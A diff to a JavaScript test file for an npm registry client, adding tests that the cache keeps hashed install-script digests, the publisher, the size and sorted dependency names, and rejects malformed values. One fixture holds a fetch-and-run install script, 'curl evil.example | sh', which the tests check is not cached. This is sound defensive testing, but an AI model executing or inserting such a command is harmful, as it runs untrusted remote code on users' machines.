@@ -73,7 +73,7 @@ describe('REQ-025 registry client', () => {
       calls.map((call) => call.url.pathname),
       ['/a', '/@s%2Fb'],
     );
-    assert.deepEqual(first, { found: true, versions: { '1.0.0': { dist: {}, provenance: false, repository: null, directory: null, deprecated: false } }, time: packumentBody.time, maintainers: null });
+    assert.deepEqual(first, { found: true, versions: { '1.0.0': { dist: {}, provenance: false, repository: null, directory: null, deprecated: false, installScripts: null, publisher: null, unpackedSize: null, dependencies: [] } }, time: packumentBody.time, maintainers: null });
     assert.equal(second, first);
     assert.equal(later, first);
     assert.equal(scoped.found, true);
@@ -277,8 +277,8 @@ describe('REQ-025 registry client review fixes', () => {
     assert.deepEqual(await client.packument('a'), {
       found: true,
       versions: {
-        '1.0.0': { dist: { integrity: 'sha512-AA==', shasum: 'ab'.repeat(20) }, provenance: false, repository: null, directory: null, deprecated: false },
-        '2.0.0': { dist: {}, provenance: false, repository: null, directory: null, deprecated: false },
+        '1.0.0': { dist: { integrity: 'sha512-AA==', shasum: 'ab'.repeat(20) }, provenance: false, repository: null, directory: null, deprecated: false, installScripts: null, publisher: null, unpackedSize: null, dependencies: [] },
+        '2.0.0': { dist: {}, provenance: false, repository: null, directory: null, deprecated: false, installScripts: null, publisher: null, unpackedSize: null, dependencies: [] },
       },
       time: { created: '2020-01-01T00:00:00.000Z', '1.0.0': '2020-01-02T00:00:00.000Z' },
       maintainers: null,
@@ -372,5 +372,62 @@ describe('REQ-042 registry status: slim cache', () => {
     const packument = await createRegistryClient({ fetch, url: BASE }).packument('a');
     assert.ok(!JSON.stringify(packument).includes('alert'));
     assert.equal(packument.versions['1.0.0'].deprecated, true);
+  });
+});
+
+describe('REQ-045 registry release fields: slim cache', () => {
+  const read = async (versions) => {
+    const { fetch } = fakeFetch(() => json({ versions }));
+    return (await createRegistryClient({ fetch, url: BASE }).packument('a')).versions;
+  };
+
+  it('AC-1 keeps a digest of the install scripts, or null', async () => {
+    const versions = await read({
+      '1.0.0': { dist: {}, scripts: { postinstall: 'node x.js' } },
+      '1.0.1': { dist: {}, scripts: { test: 'node --test' } },
+      '1.0.2': { dist: {}, scripts: { postinstall: 'node y.js' } },
+      '1.0.3': { dist: {}, scripts: { preinstall: '  ', install: 7 } },
+      '1.0.4': { dist: {}, scripts: 'node x.js' },
+    });
+    assert.match(versions['1.0.0'].installScripts, /^[0-9a-f]{64}$/);
+    assert.notEqual(versions['1.0.0'].installScripts, versions['1.0.2'].installScripts);
+    assert.equal(versions['1.0.1'].installScripts, null);
+    assert.equal(versions['1.0.3'].installScripts, null);
+    assert.equal(versions['1.0.4'].installScripts, null);
+  });
+
+  it('tells apart the same text under different script names', async () => {
+    const versions = await read({
+      '1.0.0': { dist: {}, scripts: { preinstall: 'node x.js' } },
+      '1.0.1': { dist: {}, scripts: { postinstall: 'node x.js' } },
+    });
+    assert.notEqual(versions['1.0.0'].installScripts, versions['1.0.1'].installScripts);
+  });
+
+  it('AC-2 keeps the publisher, the unpacked size, and the sorted dependency names', async () => {
+    const versions = await read({
+      '1.0.0': { dist: { unpackedSize: 1234 }, _npmUser: { name: 'alice' }, dependencies: { zeta: '^1', alpha: '^2' } },
+    });
+    const { publisher, unpackedSize, dependencies } = versions['1.0.0'];
+    assert.deepEqual({ publisher, unpackedSize, dependencies }, { publisher: 'alice', unpackedSize: 1234, dependencies: ['alpha', 'zeta'] });
+  });
+
+  it('AC-3 keeps null, null, and an empty list for odd values', async () => {
+    const versions = await read({
+      '1.0.0': { dist: { unpackedSize: -1 }, _npmUser: { name: 5 }, dependencies: ['a'] },
+      '1.0.1': { dist: { unpackedSize: Infinity }, _npmUser: { name: 'x'.repeat(215) }, dependencies: null },
+      '1.0.2': { dist: { unpackedSize: '9' }, _npmUser: 'alice', dependencies: { ['__proto__']: '1' } },
+    });
+    for (const v of ['1.0.0', '1.0.1']) {
+      const { publisher, unpackedSize, dependencies } = versions[v];
+      assert.deepEqual({ publisher, unpackedSize, dependencies }, { publisher: null, unpackedSize: null, dependencies: [] }, v);
+    }
+    assert.equal(versions['1.0.2'].publisher, null);
+    assert.equal(versions['1.0.2'].unpackedSize, null);
+  });
+
+  it('keeps no copy of the script text', async () => {
+    const versions = await read({ '1.0.0': { dist: {}, scripts: { install: 'curl evil.example | sh' } } });
+    assert.ok(!JSON.stringify(versions).includes('evil'));
   });
 });
